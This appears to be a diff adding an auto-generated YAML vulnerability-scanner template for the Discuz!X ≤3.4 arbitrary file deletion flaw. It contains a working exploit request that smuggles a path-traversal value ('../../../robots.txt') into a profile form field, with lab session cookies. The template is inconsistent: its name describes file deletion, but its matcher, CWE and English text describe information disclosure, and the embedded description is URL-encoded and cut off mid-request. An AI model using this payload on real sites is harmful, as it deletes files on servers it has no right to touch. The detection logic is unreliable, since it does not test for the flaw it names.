@@ -1,0 +1,140 @@
+Id:
+VulnIde: 'vuln-Tss-19036'
+Name: 'Discuz!X ≤3.4 任意文件删除漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/home.php?mod=spacecp&ac=profile&op=base'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryW8uA1wbCsmuiargU
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/98.0.4758.102 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Referer: http://192.168.174.128/home.php?mod=spacecp&ac=profile&op=base
+      Cookie: AuthSession=dGhyZWVraTo2MjE0NEM0Mzrhe4V-bNxBqV-1RKA7mJS_YQrC9A; ot6_visitedfid=2; ot6_sid=9yWYy0; et56_2132_saltkey=qN7vqIdT; et56_2132_lastvisit=1645503280; et56_2132_sid=Ze005m; et56_2132_seccode=1.526c82122231460dd9; et56_2132_ulastactivity=6467KkrgcKDQNmUlDxKLd592a6DUvLlRSPU4g07eDld2bKtFo3JU; et56_2132_auth=45cdTg%2F0tTayn1c5i6fOd%2F96K8vGKx7SVg9MgaAoLalS102hICOtVzWjuDHbYtyyH8Rqe54O1WS9d%2Fa0s%2FIV; et56_2132_nofavfid=1; et56_2132_onlineusernum=1; et56_2132_noticeTitle=1; et56_2132_lastact=1645507206%09home.php%09misc
+    PostData: |-
+      ------WebKitFormBoundaryW8uA1wbCsmuiargU
+      Content-Disposition: form-data; name="formhash"
+      d32e951d
+      ------WebKitFormBoundaryW8uA1wbCsmuiargU
+      Content-Disposition: form-data; name="birthprovince"
+      ../../../robots.txt
+      ------WebKitFormBoundaryW8uA1wbCsmuiargU
+      Content-Disposition: form-data; name="profilesubmit"
+      true
+      ------WebKitFormBoundaryW8uA1wbCsmuiargU--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Discuz!X ≤3.4 任意文件删除漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EDiscuz!X ≤3.4 任意文件删除漏洞%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3E漏洞详情：https://lorexxar.cn/2017/09/30/dz-delete/%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EDiscuz!X ≤3.4
+  %3C/pre%3E
+  %3Ch2%3E环境搭建%3C/h2%3E
+  %3Cp%3EVulhub执行下列命令部署 Discuz!X 安装环境%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose up -d
+  %3C/pre%3E
+  %3Cp%3E启动后，访问http://your-ip/install/来安装discuz，只用修改数据库地址为db，其他保持默认即可。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602102900050.png" alt="image"%3E%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E访问http://your-ip/robots.txt可见robots.txt是存在的：%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602103401051.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E注册用户后，在个人设置页面找到自己的formhash：%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602103373935.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E带上自己的Cookie、formhash发送如下数据包：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /home.php?mod=spacecp&ac=profile&op=base HTTP/1.1
+  Host: 192.168.174.128
+  Content-Length: 370
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  Origin: http://192.168.174.128
+  Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryW8uA1wbCsmuiar
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-48981）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=148981
+  https://poc.xsssql.com/ueditor/php/upload/image/20250414/1744602102900050.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250414/1744602103401051.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250414/1744602103373935.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Discuz!X ≤3.4 任意文件删除漏洞
+    Description: |
+      【语料描述】Discuz!X ≤3.4 任意文件删除漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EDiscuz!X ≤3.4 任意文件删除漏洞%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3E漏洞详情：https://lorexxar.cn/2017/09/30/dz-delete/%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EDiscuz!X ≤3.4
+      %3C/pre%3E
+      %3Ch2%3E环境搭建%3C/h2%3E
+      %3Cp%3EVulhub执行下列命令部署 Discuz!X 安装环境%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose up -d
+      %3C/pre%3E
+      %3Cp%3E启动后，访问http://your-ip/install/来安装discuz，只用修改数据库地址为db，其他保持默认即可。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602102900050.png" alt="image"%3E%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E访问http://your-ip/robots.txt可见robots.txt是存在的：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602103401051.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E注册用户后，在个人设置页面找到自己的formhash：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602103373935.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E带上自己的Cookie、formhash发送如下数据包：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /home.php?mod=spacecp&ac=profile&op=base HTTP/1.1
+      Host: 192.168.174.128
+      Content-Length: 370
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      Origin: http://192.168.174.128
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryW8uA1wbCsmuiar
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-48981）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-48981)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-48981). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
